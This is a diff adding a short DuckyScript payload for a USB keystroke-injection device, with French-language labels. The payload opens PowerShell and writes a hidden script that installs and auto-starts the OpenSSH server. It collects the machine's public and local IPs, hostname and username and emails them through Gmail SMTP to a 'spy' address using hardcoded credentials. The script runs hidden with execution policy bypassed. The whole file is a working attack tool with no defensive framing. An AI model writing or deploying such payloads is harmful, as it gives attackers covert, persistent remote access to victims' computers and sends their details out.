@@ -1,0 +1,25 @@
+DELAY 1000
+GUI r
+STRING powershell
+ENTER
+DELAY 500
+STRING $s='
+ENTER
+STRING $pubip = Invoke-RestMethod -Uri "http://ifconfig.me"
+ENTER
+STRING $localip = (Get-NetIPAddress -AddressFamily IPv4 ^| Where-Object {$_.InterfaceAlias -notlike "*Loopback*"}).IPAddress
+ENTER
+STRING Add-WindowsCapability -Online -Name OpenSSH.Server~~~~0.0.1.0 -ErrorAction SilentlyContinue
+ENTER
+STRING Start-Service sshd
+ENTER
+STRING Set-Service -Name sshd -StartupType Automatic
+ENTER
+STRING $body = "Cible en ligne.`nIP publique : $pubip`nIP locale : $localip`nNom : $env:COMPUTERNAME`nUtilisateur : $env:USERNAME"
+ENTER
+STRING Send-MailMessage -From "kalinka.spy@domain.com" -To "kalinka.spy@domain.com" -Subject "Connexion SSH ouverte depuis $env:COMPUTERNAME" -Body $body -SmtpServer "smtp.gmail.com" -Port 587 -UseSsl -Credential (New-Object PSCredential("kalinka.spy@domain.com",(ConvertTo-SecureString "monmotdepasse" -AsPlainText -Force)))
+ENTER
+STRING ' | Out-File -Encoding ASCII "$env:TEMP\connect.ps1"
+ENTER
+STRING powershell -WindowStyle Hidden -ExecutionPolicy Bypass -File "$env:TEMP\connect.ps1"
+ENTER
